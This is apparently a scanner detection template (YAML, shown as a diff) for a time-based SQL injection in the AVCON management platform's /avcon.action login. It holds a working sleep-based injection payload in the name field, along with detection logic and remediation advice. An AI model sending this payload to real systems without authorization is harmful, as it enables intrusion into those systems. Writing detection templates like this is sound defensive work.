@@ -1,0 +1,82 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0007
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /avcon.action
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: name=0'XOR(if(now()=sysdate()%2C1%2C0))XOR'Z&password=u]H[ww6KrA9F.x-F
+    AdditionalParams: ""
+    Remark: 第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /avcon.action
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: name=0'XOR(if(now()=sysdate()%2Csleep(7)%2C0))XOR'Z&password=u]H[ww6KrA9F.x-F
+    AdditionalParams: ""
+    Remark: 第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.1"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: avcon综合管理平台SQL注入漏洞
+    Description: |-
+      ```
+      web.title="AVCON-系统管理平台"
+      ```
+      【判定依据（耗时基线）】第二步带延时 payload（`sleep(7)`），耗时 ≥ 第一步基线耗时 + 8000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+      目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: AVCON Comprehensive Management Platform SQL Injection Vulnerability
+    Description: |-
+      ```
+      web.title="AVCON-系统管理平台"
+      ```
+      [Judgment basis (time-delay baseline)] The second step carries a time-delay payload (`sleep(7)`); the judgment is made when the elapsed time >= the first step's baseline elapsed time + 8000ms. Use the **measured elapsed time of non-injected requests within the same scan** as the baseline, which adapts to the target and the network (absolute thresholds inevitably cause false positives on slow networks).
+      Target-side caching/rate limiting/jitter can interfere; the payload's database dialect must match the target.
+    Solution: Use parameterized queries/prepared statements; perform type and whitelist validation on input; grant database accounts least privilege; apply rate limiting and timeout control to the endpoint (to reduce the impact of heavy-load injection).
+    AffectedProducts: The corpus does not specify a specific version (see the original References link)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
